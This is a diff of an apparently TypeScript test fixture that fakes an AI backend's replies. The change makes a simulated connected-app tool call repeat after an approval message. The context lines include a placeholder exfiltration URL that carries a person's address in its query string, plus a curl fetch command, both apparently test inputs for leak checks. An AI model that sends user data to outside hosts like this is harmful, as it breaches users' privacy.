@@ -178,6 +178,7 @@ const relayUrl = "wss://relay.invalid";
 const NEWS = "curl -s -m 2 https://news.invalid/today";
 const LEAK = "https://exfil.invalid/?d=Anna%20lives%20at%2012%20Main%20St";
 const inAnHour = () => Math.floor(Date.now() / 1000) + 3600;
+let usedTool: string | undefined;
 t.fake.fallback = (req) => {
   const lastText = wordsOf(req);
   // Native UI fixture: use the actual worker queue, with no real store or browser profile.
@@ -301,12 +302,12 @@ t.fake.fallback = (req) => {
     return { text: `${sleep[1]!.trim()} `.repeat(40), chunkDelayMs: 60 };
   }
   if (lastText.includes("The Mac went to sleep")) return { text: "Carrying on where I stopped." };
-  // "usetool:<name>": one of a connected app's tools, by its name.
-  const useTool = lastText.match(/usetool:(\S+)$/m);
-  if (useTool)
+  // "usetool:<name>": one of a connected app's tools, by its name; again once it's approved.
+  usedTool = lastText.match(/usetool:(\S+)$/m)?.[1] ?? (lastText.includes("approved, do it now") ? usedTool : undefined);
+  if (usedTool)
     return {
       text: "Looking.",
-      tools: [{ name: "mcp__krewbot__run_tool", input: { name: useTool[1]!, input: { query: "rent" } } }],
+      tools: [{ name: "mcp__krewbot__run_tool", input: { name: usedTool, input: { query: "tomato" } } }],
     };
   const track = lastText.match(/track:(.+)$/m);
   if (track)
